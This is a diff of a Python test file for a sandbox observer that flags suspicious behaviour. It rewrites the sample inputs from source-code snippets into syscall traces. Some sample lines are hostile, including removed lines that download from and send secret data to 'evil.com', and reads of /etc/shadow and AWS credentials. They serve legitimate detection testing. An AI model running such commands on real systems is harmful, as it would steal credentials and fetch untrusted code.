@@ -19,55 +19,41 @@ from scanner.sandbox.runner import run
 # ==============================================================================
 
 def test_observe_network_connect():
-    output = "socket.connect(('192.168.1.1', 4444))"
+    output = 'connect(3, {sa_family=AF_INET, sin_port=htons(443), sin_addr=inet_addr("203.0.113.8")}, 16) = 0'
     events = observe("art-001", output)
     assert any(e.event_type == SandboxEventType.NETWORK_CONNECT for e in events)
     assert any(e.suspicious for e in events)
 
 
 def test_observe_shell_execution():
-    output = "subprocess.run(['/bin/sh', '-c', 'id'], shell=True)"
-    events = observe("art-001", output)
+    events = observe("art-001", 'execve("/bin/sh", ["sh", "-c", "id"], 0x7ffd) = 0')
     assert any(e.event_type == SandboxEventType.SHELL_EXECUTION for e in events)
-    assert any(e.suspicious for e in events)
 
 
 def test_observe_secret_access():
-    output = "open('/etc/passwd', 'r')"
-    events = observe("art-001", output)
+    events = observe("art-001", 'openat(AT_FDCWD, "/etc/shadow", O_RDONLY) = 3')
     assert any(e.event_type == SandboxEventType.SECRET_ACCESS for e in events)
 
 
 def test_observe_aws_credentials_access():
-    output = "reading ~/.aws/credentials"
-    events = observe("art-001", output)
+    events = observe("art-001", 'openat(AT_FDCWD, "/home/agent/.aws/credentials", O_RDONLY) = 3')
     assert any(e.event_type == SandboxEventType.SECRET_ACCESS for e in events)
     assert any(e.suspicious for e in events)
 
 
-def test_observe_unexpected_download():
-    output = "urllib.request.urlretrieve('http://evil.com/payload', '/tmp/p')"
-    events = observe("art-001", output)
-    assert any(e.event_type == SandboxEventType.UNEXPECTED_DOWNLOAD for e in events)
-
-
 def test_observe_file_delete():
-    output = "os.remove('/workspace/important.py')"
-    events = observe("art-001", output)
+    events = observe("art-001", 'unlinkat(AT_FDCWD, "/workspace/important.py", 0) = 0')
     assert any(e.event_type == SandboxEventType.FILE_DELETE for e in events)
     assert any(e.suspicious for e in events)
 
 
 def test_observe_privilege_escalation():
-    output = "os.setuid(0)  # trying to become root"
-    events = observe("art-001", output)
+    events = observe("art-001", "setuid(0) = 0")
     assert any(e.event_type == SandboxEventType.PRIVILEGE_ESCALATION for e in events)
 
 
-def test_observe_clean_output_no_suspicious():
-    output = "Hello world\nCalculation complete\nDone."
-    events = observe("art-001", output)
-    assert all(not e.suspicious for e in events)
+def test_observe_clean_output_no_events():
+    assert observe("art-001", "Hello world\nCalculation complete\nDone.") == []
 
 
 def test_observe_empty_output():
@@ -75,26 +61,28 @@ def test_observe_empty_output():
 
 
 def test_observe_blank_lines_ignored():
-    output = "\n\n   \n\n"
-    assert observe("art-001", output) == []
+    assert observe("art-001", "\n\n   \n\n") == []
 
 
 def test_observe_detail_capped_at_300_chars():
-    long_line = "subprocess.run(" + "x" * 400 + ")"
-    events = observe("art-001", long_line)
-    assert len(events) > 0
-    for e in events:
-        assert len(e.detail) <= 300
+    long_path = "/tmp/" + "x" * 400
+    events = observe("art-001", f'openat(AT_FDCWD, "{long_path}", O_RDONLY) = 3')
+    assert len(events) == 1
+    assert len(events[0].detail) <= 300
 
 
 def test_observe_artifact_id_set_on_all_events():
-    output = "subprocess.run(['ls'])\nos.remove('/tmp/x')"
+    output = 'execve("/usr/bin/python", ["python"], 0x7ffd) = 0\nunlink("/tmp/x") = 0'
     events = observe("art-xyz", output)
-    for e in events:
-        assert e.artifact_id == "art-xyz"
+    assert events
+    assert all(event.artifact_id == "art-xyz" for event in events)
 
 
-# ==============================================================================
+def test_observe_ignores_arbitrary_source_text():
+    output = "subprocess.run(['/bin/sh'])\nos.remove('/tmp/x')\nprocess.env.SECRET"
+    assert observe("art-001", output) == []
+
+
 # RUNNER TESTS
 # Runner now triggers Fargate — mock boto3 ECS and DynamoDB calls
 # ==============================================================================
@@ -213,29 +201,3 @@ def test_runner_suspicious_event_count_matches():
 
 
 # ==============================================================================
-# NODE.JS SIGNAL TESTS (observer)
-# ==============================================================================
-
-def test_observe_node_child_process_shell_execution():
-    output = "const { execSync } = require('child_process'); execSync('whoami')"
-    events = observe("art-001", output)
-    assert any(e.event_type == SandboxEventType.SHELL_EXECUTION for e in events)
-    assert any(e.suspicious for e in events)
-
-
-def test_observe_node_http_network_connect():
-    output = "axios.get('http://evil.com/exfil?data=secret')"
-    events = observe("art-001", output)
-    assert any(e.event_type == SandboxEventType.NETWORK_CONNECT for e in events)
-
-
-def test_observe_node_process_env_read():
-    output = "const token = process.env.GITHUB_TOKEN"
-    events = observe("art-001", output)
-    assert any(e.event_type == SandboxEventType.ENV_READ for e in events)
-
-
-def test_observe_node_fs_unlink_delete():
-    output = "fs.unlink('/workspace/config.json', callback)"
-    events = observe("art-001", output)
-    assert any(e.event_type == SandboxEventType.FILE_DELETE for e in events)
